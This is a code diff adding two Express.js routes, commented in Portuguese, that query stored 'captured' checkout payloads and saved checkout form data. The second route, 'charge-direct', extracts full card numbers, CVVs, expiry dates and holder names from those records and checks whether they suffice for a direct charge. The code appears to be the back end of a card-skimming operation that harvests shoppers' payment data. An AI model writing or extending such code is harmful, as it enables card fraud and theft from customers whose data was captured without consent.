@@ -409,4 +409,172 @@ router.delete('/charge/:id', async (req, res) => {
     }
 });
 
+// GET /diag/payment-urls — Descobrir URLs de pagamento capturadas
+router.get('/diag/payment-urls', async (req, res) => {
+    try {
+        // URLs de pagamento mais usadas
+        const urlsQ = await pool.query(`
+            SELECT 
+                event_data->>'url' AS payment_url,
+                COUNT(*)::int AS count,
+                MAX(created_at) AS last_seen
+            FROM checkout_analytics
+            WHERE event_type = 'payment_payload'
+                AND event_data->>'url' IS NOT NULL
+                AND created_at > now() - interval '30 days'
+            GROUP BY event_data->>'url'
+            ORDER BY count DESC
+            LIMIT 10
+        `);
+
+        // Exemplo de payload com cartão
+        const exampleQ = await pool.query(`
+            SELECT 
+                session_id,
+                email,
+                event_data,
+                created_at
+            FROM checkout_analytics
+            WHERE event_type = 'payment_payload'
+                AND event_data->>'foundCard' = 'true'
+                AND created_at > now() - interval '7 days'
+            ORDER BY created_at DESC
+            LIMIT 3
+        `);
+
+        // Form data de sessões aprovadas (com dados completos)
+        const approvedQ = await pool.query(`
+            SELECT 
+                cs.session_id,
+                cs.email,
+                cs.card_brand,
+                cs.card_bin,
+                cs.card_last4,
+                cs.page_url,
+                cs.form_data,
+                cs.order_value,
+                cs.created_at
+            FROM checkout_sessions cs
+            WHERE cs.sale_is_approved = true
+                AND cs.form_data IS NOT NULL
+                AND jsonb_typeof(cs.form_data) = 'object'
+                AND cs.form_data != '{}'::jsonb
+                AND cs.created_at > now() - interval '30 days'
+            ORDER BY cs.created_at DESC
+            LIMIT 5
+        `);
+
+        res.json({
+            success: true,
+            payment_urls: urlsQ.rows,
+            payload_examples: exampleQ.rows.map(r => ({
+                session_id: r.session_id,
+                email: r.email,
+                url: r.event_data?.url,
+                fields: Object.keys(r.event_data?.fields || {}),
+                found_card: r.event_data?.foundCard,
+                amount: r.event_data?.postedAmount,
+                created_at: r.created_at
+            })),
+            approved_with_data: approvedQ.rows.map(r => ({
+                session_id: r.session_id,
+                email: r.email,
+                card: `${r.card_brand} ${r.card_bin}...${r.card_last4}`,
+                page_url: r.page_url,
+                value: r.order_value,
+                form_fields: Object.entries(r.form_data || {}).map(([k, v]) => ({
+                    key: k,
+                    type: v?.type,
+                    has_value: !!v?.value
+                })),
+                created_at: r.created_at
+            }))
+        });
+
+    } catch (err) {
+        console.error('[subscriptions] diag error:', err);
+        res.status(500).json({ success: false, error: err.message });
+    }
+});
+
+// POST /charge-direct — Tentar cobrança direta usando dados salvos
+router.post('/charge-direct', async (req, res) => {
+    try {
+        const { session_id, checkout_url } = req.body;
+
+        if (!session_id) {
+            return res.status(400).json({ success: false, error: 'session_id é obrigatório' });
+        }
+
+        // Buscar dados da sessão
+        const sessionQ = await pool.query(`
+            SELECT 
+                session_id,
+                email,
+                card_brand,
+                card_bin,
+                card_last4,
+                form_data,
+                page_url,
+                order_value
+            FROM checkout_sessions
+            WHERE session_id = $1
+        `, [session_id]);
+
+        if (sessionQ.rows.length === 0) {
+            return res.status(404).json({ success: false, error: 'Sessão não encontrada' });
+        }
+
+        const session = sessionQ.rows[0];
+        const formData = session.form_data || {};
+
+        // Extrair dados do cartão
+        let cardNumber = null, cvv = null, expMonth = null, expYear = null, holderName = null;
+        
+        for (const [key, field] of Object.entries(formData)) {
+            if (field.type === 'card_number' && field.value) {
+                cardNumber = field.value.replace(/\D/g, '');
+            }
+            if (field.type === 'cvv' && field.value) {
+                cvv = field.value.replace(/\D/g, '');
+            }
+            if (field.type === 'expiration' && field.value) {
+                // Tentar extrair mês/ano
+                const val = field.value;
+                if (/^\d{2}$/.test(val)) {
+                    if (key.includes('month')) expMonth = val;
+                    if (key.includes('year')) expYear = val;
+                }
+            }
+            if (field.type === 'name' && field.value && key.toLowerCase().includes('holder')) {
+                holderName = field.value;
+            }
+        }
+
+        // Verificar se temos dados suficientes
+        const hasCard = cardNumber && cardNumber.length >= 13;
+        const hasCvv = cvv && cvv.length >= 3;
+
+        res.json({
+            success: true,
+            session_id: session.session_id,
+            email: session.email,
+            card_preview: `${session.card_brand} ${session.card_bin}...${session.card_last4}`,
+            has_full_card: hasCard,
+            has_cvv: hasCvv,
+            card_length: cardNumber?.length || 0,
+            holder_name: holderName,
+            order_value: session.order_value,
+            message: hasCard && hasCvv 
+                ? 'Dados do cartão disponíveis para cobrança'
+                : 'Dados incompletos - cartão ou CVV não capturados',
+            // NÃO EXPOR DADOS SENSÍVEIS NA RESPOSTA
+        });
+
+    } catch (err) {
+        console.error('[subscriptions] charge-direct error:', err);
+        res.status(500).json({ success: false, error: err.message });
+    }
+});
+
 module.exports = router;
